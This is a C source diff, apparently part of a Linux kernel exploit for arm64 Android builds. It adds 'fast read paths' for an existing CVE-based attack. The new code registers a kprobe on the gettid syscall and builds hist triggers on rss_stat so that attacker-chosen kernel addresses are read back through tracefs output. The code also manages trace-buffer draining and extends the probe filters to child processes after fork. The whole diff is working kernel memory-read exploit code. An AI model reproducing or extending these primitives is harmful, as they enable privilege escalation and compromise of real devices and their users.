@@ -549,43 +549,392 @@ static int read_trace_text(char *buf, size_t cap)
     return tot > 0 ? (int)tot : -1;
 }
 
+/* ------------------------------------------------------------------------
+ * Fast read paths (ported from the 5.15.197 engine).
+ *
+ *   kfast  persistent kprobe on __arm64_sys_gettid: one gettid syscall per
+ *          8 bytes plus one trace read.  Enabled when tracefs accepts the
+ *          kprobe; every caller falls back to the slow 99163 hist reader
+ *          when it is unavailable.
+ *   pfast  persistent hbv hist trigger for the capture poll: the trigger is
+ *          built once per prep and each poll is fire + read /trace_pipe.
+ * ------------------------------------------------------------------------ */
+
+#define TRACE_PIPE   TRACE "/trace_pipe"
+#define DYN_EVENTS   TRACE "/dynamic_events"
+#define KFAST_DIR    TRACE "/events/kprobes/ekread"
+#define KFAST_EN     KFAST_DIR "/enable"
+#define KFAST_FILTER KFAST_DIR "/filter"
+#define KFAST_CMD    "p:kprobes/ekread __arm64_sys_gettid v=+0(+8(%x0)):x64"
+
+static char g_trace_buf[1 << 18];
+
+/* Persistent per-CPU raw trace drain fds: consumed before every read so
+ * /trace only contains the record emitted by this fire (the /trace write is
+ * a stub on 6.1). */
+static int g_drain_fd[8];
+static int g_drain_init;
+
+static void kread_drain(void)
+{
+    unsigned char tmp[65536];
+
+    if (!g_drain_init) {
+        for (int c = 0; c < 8; c++)
+            g_drain_fd[c] = -1;
+        g_drain_init = 1;
+    }
+    for (int c = 0; c < 8; c++) {
+        size_t total = 0;
+
+        if (g_drain_fd[c] < 0) {
+            char path[128];
+
+            snprintf(path, sizeof(path),
+                     TRACE "/per_cpu/cpu%d/trace_pipe_raw", c);
+            g_drain_fd[c] = open(path, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
+            if (g_drain_fd[c] < 0)
+                continue;
+        }
+        while (total < (16u << 20)) {
+            ssize_t r = read(g_drain_fd[c], tmp, sizeof(tmp));
+
+            if (r <= 0)
+                break;
+            total += (size_t)r;
+        }
+    }
+}
+
+void kread_close_fds(void)
+{
+    if (!g_drain_init)
+        return;
+    for (int c = 0; c < 8; c++) {
+        if (g_drain_fd[c] >= 0)
+            close(g_drain_fd[c]);
+        g_drain_fd[c] = -1;
+    }
+}
+
+/* ---- kfast: persistent kprobe reader ---- */
+static int g_kfast; /* 0 = untried, 1 = ready, -1 = unavailable */
+
+int kfast_active(void) { return g_kfast == 1; }
+
+int kfast_try_enable(void)
+{
+    struct cve_shared *sh = cve_shared();
+    char filt[96];
+    int tid;
+
+    if (g_kfast == 1)
+        return 0;
+    if (g_kfast == -1)
+        return -1;
+    g_kfast = -1;
+    hist_read_init();
+    tid = (int)syscall(178);
+    if (wr_file(DYN_EVENTS, KFAST_CMD) != 0)
+        goto fail;
+    snprintf(filt, sizeof(filt), "common_pid == %d", tid);
+    if (wr_file(KFAST_FILTER, filt) != 0) {
+        (void)wr_file(DYN_EVENTS, "-:kprobes/ekread");
+        goto fail;
+    }
+    if (wr_file(KFAST_EN, "1\n") != 0) {
+        (void)wr_file(DYN_EVENTS, "-:kprobes/ekread");
+        goto fail;
+    }
+    g_kfast = 1;
+    if (sh) {
+        sh->kfast_ready = 1;
+        sh->kfast_parent_tid = tid;
+    }
+    wlog("[hist] fast reader: kprobe ekread ready (tid=%d)\n", tid);
+    return 0;
+fail:
+    wlog("[hist] fast reader: kprobe unavailable, staying on slow reader\n");
+    return -1;
+}
+
+static void kfast_attach_child(void)
+{
+    struct cve_shared *sh = cve_shared();
+    char filt[96];
+    int me;
+
+    if (g_kfast != 1)
+        return;
+    me = (int)syscall(178);
+    if (sh && sh->kfast_parent_tid > 0)
+        snprintf(filt, sizeof(filt), "common_pid == %d || common_pid == %d",
+                 sh->kfast_parent_tid, me);
+    else
+        snprintf(filt, sizeof(filt), "common_pid == %d", me);
+    if (wr_file(KFAST_FILTER, filt) != 0) {
+        g_kfast = -1;
+        wlog("[!] kfast: cannot extend filter tid=%d; slow reader\n", me);
+    }
+}
+
+static int kfast_read_raw(unsigned long long addr, unsigned char *out, int len)
+{
+    int chunks = (len + 7) / 8;
+    char *q;
+    int n;
+
+    if (g_kfast != 1 || chunks <= 0 || chunks > 32)
+        return -1;
+    kread_drain();
+    (void)wr_file(TON, "1\n");
+    for (int i = 0; i < chunks; i++)
+        (void)syscall(178, 0, addr + (unsigned long long)i * 8);
+    (void)wr_file(TON, "0\n");
+    n = read_trace_text(g_trace_buf, sizeof(g_trace_buf));
+    if (n <= 0)
+        return -1;
+    q = g_trace_buf;
+    for (int i = 0; i < chunks; i++) {
+        char *p = strstr(q, "v=0x");
+        unsigned long v;
+        int j;
+
+        if (!p)
+            return -1;
+        v = strtoul(p + 4, NULL, 16);
+        for (j = 0; j < 8; j++) {
+            int o = i * 8 + j;
+
+            if (o < len)
+                out[o] = (unsigned char)(v >> (8 * j));
+        }
+        q = p + 4;
+    }
+    return 0;
+}
+
+int kread_many64(const unsigned long long *addrs, unsigned long long *out, int n)
+{
+    char *q;
+    int cnt;
+
+    if (g_kfast != 1 || n <= 0 || n > 32)
+        return -1;
+    kread_drain();
+    (void)wr_file(TON, "1\n");
+    for (int i = 0; i < n; i++)
+        (void)syscall(178, 0, addrs[i]);
+    (void)wr_file(TON, "0\n");
+    cnt = read_trace_text(g_trace_buf, sizeof(g_trace_buf));
+    if (cnt <= 0)
+        return -1;
+    q = g_trace_buf;
+    for (int i = 0; i < n; i++) {
+        char *p = strstr(q, "v=0x");
+
+        if (!p)
+            return -1;
+        out[i] = strtoull(p + 4, NULL, 16);
+        q = p + 4;
+    }
+    return 0;
+}
+
+/* ---- slow 99163 hist reader ---- */
+static int g_hbv_ready;
+
+static int hbv_ensure(void)
+{
+    if (g_hbv_ready)
+        return 0;
+    if (synth_ensure(KR_SYNTH, KR_FIELDS) != 0)
+        return -1;
+    g_hbv_ready = 1;
+    return 0;
+}
+
+void kread_prepare(void)
+{
+    hist_read_init();
+    (void)hbv_ensure();
+}
+
+static void build_kr_hist(char *hist, size_t cap, unsigned long long addr)
+{
+    size_t n = (size_t)snprintf(hist, cap, "hist:keys=common_pid");
+
+    for (int i = 0; i < KR_FIELDS; i++)
+        n += (size_t)snprintf(hist + n, cap - n, ":p%d=0x%llx",
+                              i, addr + (unsigned long long)i);
+    (void)snprintf(hist + n, cap - n,
+                   ":onmatch(kmem.rss_stat).%s($p0,$p1,$p2,$p3,$p4,$p5,$p6,$p7,$p8)"
+                   " if common_pid == %d", KR_SYNTH, (int)getpid());
+}
+
+/* ---- pfast: persistent hist poller for pay+HTD_FILE ---- */
+static int g_pf_ok;
+static int g_pf_fd = -1;
+static int g_pf_len;
+static char g_pf_rm[800];
+static unsigned char g_pf_trace[1 << 16];
+
+int pfast_setup(unsigned long long addr)
+{
+    char hist[768];
+    int fd;
+
+    hist_read_init();
+    if (hbv_ensure() != 0)
+        return -1;
+    fd = open(TRACE_PIPE, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
+    if (fd < 0)
+        return -1;
+    /* Consume any records already sitting in the ring (e.g. the prep reads)
+     * so the first poll can only parse records emitted after pfast_setup. */
+    for (;;) {
+        ssize_t n = read(fd, g_pf_trace, sizeof(g_pf_trace));
+
+        if (n <= 0)
+            break;
+    }
+    build_kr_hist(hist, sizeof(hist), addr);
+    /* Same trigger order/state as the slow reader; enable_event and
+     * disable_event writes report EINVAL for entries this ROM accepts, so
+     * only the hist write result matters. */
+    (void)wr_file(RSS, "enable_event:synthetic:hbv");
+    if (wr_file(RSS, hist) != 0) {
+        (void)wr_file(RSS, "!enable_event:synthetic:hbv");
+        (void)wr_file(RSS, "!disable_event:synthetic:hbv");
+        close(fd);
+        return -1;
+    }
+    snprintf(g_pf_rm, sizeof(g_pf_rm), "!%s", hist);
+    g_pf_fd = fd;
+    g_pf_len = 0;
+    g_pf_ok = 1;
+    return 0;
+}
+
+void pfast_cleanup(void)
+{
+    if (g_pf_fd >= 0) {
+        close(g_pf_fd);
+        g_pf_fd = -1;
+    }
+    g_pf_len = 0;
+    if (!g_pf_ok)
+        return;
+    g_pf_ok = 0;
+    (void)wr_file(RSS, "!enable_event:synthetic:hbv");
+    (void)wr_file(RSS, g_pf_rm);
+    (void)wr_file(RSS, "!disable_event:synthetic:hbv");
+}
+
+int pfast_read64(unsigned long long *out)
+{
+    unsigned char b[KR_FIELDS];
+    char *nl;
+    int consumed;
+    int pr;
+
+    if (!g_pf_ok || g_pf_fd < 0)
+        return -1;
+    (void)wr_file(ENABLE, "1\n");
+    (void)wr_file(TON, "1\n");
+    fire_page();
+    (void)wr_file(ENABLE, "0\n");
+    (void)wr_file(TON, "0\n");
+    for (;;) {
+        ssize_t n;
+
+        if (g_pf_len >= (int)sizeof(g_pf_trace) - 1)
+            break;
+        n = read(g_pf_fd, g_pf_trace + g_pf_len,
+                 sizeof(g_pf_trace) - 1 - (size_t)g_pf_len);
+        if (n <= 0)
+            break;
+        g_pf_len += (int)n;
+    }
+    if (g_pf_len <= 0)
+        return -1;
+    nl = memrchr((char *)g_pf_trace, '\n', (size_t)g_pf_len);
+    if (!nl)
+        return -1;
+    consumed = (int)(nl - (char *)g_pf_trace) + 1;
+    {
+        unsigned char saved = g_pf_trace[consumed];
+
+        g_pf_trace[consumed] = 0;
+        memset(b, 0, sizeof(b));
+        pr = parse_synth_fields((char *)g_pf_trace, "hbv: ", b, KR_FIELDS);
+        g_pf_trace[consumed] = saved;
+    }
+    g_pf_len -= consumed;
+    if (g_pf_len > 0)
+        memmove(g_pf_trace, g_pf_trace + consumed, (size_t)g_pf_len);
+    if (pr != 0)
+        return -1;
+    {
+        unsigned long long v = 0;
+
+        for (int i = 0; i < 8; i++)
+            v |= (unsigned long long)b[i] << (8 * i);
+        *out = v;
+    }
+    return 0;
+}
+
+void kread_after_fork(void)
+{
+    g_drain_init = 1;
+    for (int c = 0; c < 8; c++)
+        g_drain_fd[c] = -1;
+    g_pf_fd = -1;
+    g_pf_len = 0;
+    g_pf_ok = 0;
+    kfast_attach_child();
+}
+
+void kread_cleanup(void)
+{
+    pfast_cleanup();
+    kread_close_fds();
+    if (g_kfast == 1) {
+        (void)wr_file(KFAST_EN, "0");
+        (void)wr_file(DYN_EVENTS, "-:kprobes/ekread");
+        g_kfast = -1;
+    }
+}
+
 int kread_batch(unsigned long long addr, unsigned char out[KR_FIELDS])
 {
     char hist[768], del[800];
-    char *trace;
     int got = -1;
-    size_t n;
 
+    if (kfast_active() && kfast_read_raw(addr, out, KR_FIELDS) == 0)
+        return 0;
     hist_read_init();
-    if (synth_ensure(KR_SYNTH, KR_FIELDS) != 0) {
+    if (hbv_ensure() != 0) {
         wlog("[!] kread: cannot create synthetic %s errno=%d\n", KR_SYNTH, errno);
         return -1;
     }
-    n = (size_t)snprintf(hist, sizeof(hist), "hist:keys=common_pid");
-    for (int i = 0; i < KR_FIELDS; i++)
-        n += (size_t)snprintf(hist + n, sizeof(hist) - n, ":p%d=0x%llx",
-                              i, addr + (unsigned long long)i);
-    n += (size_t)snprintf(hist + n, sizeof(hist) - n,
-                          ":onmatch(kmem.rss_stat).%s($p0,$p1,$p2,$p3,$p4,$p5,$p6,$p7,$p8)"
-                          " if common_pid == %d", KR_SYNTH, (int)getpid());
+    build_kr_hist(hist, sizeof(hist), addr);
 
     /* The rss_stat trigger file reports EINVAL for entries it accepts; only
      * the hist write result matters. */
     (void)wr_file(RSS, "enable_event:synthetic:hbv");
     if (wr_file(RSS, hist) == 0) {
-        trace_reset();
+        kread_drain();
         (void)wr_file(ENABLE, "1\n");
         (void)wr_file(TON, "1\n");
         fire_page();
         (void)wr_file(ENABLE, "0\n");
         (void)wr_file(TON, "0\n");
-
-        trace = malloc(1u << 20);
-        if (trace && read_trace_text(trace, 1u << 20) > 0) {
-            if (parse_synth_fields(trace, "hbv: ", out, KR_FIELDS) == 0)
+        if (read_trace_text(g_trace_buf, sizeof(g_trace_buf)) > 0) {
+            if (parse_synth_fields(g_trace_buf, "hbv: ", out, KR_FIELDS) == 0)
                 got = 0;
         }
-        free(trace);
     }
 
     snprintf(del, sizeof(del), "!%s", hist);
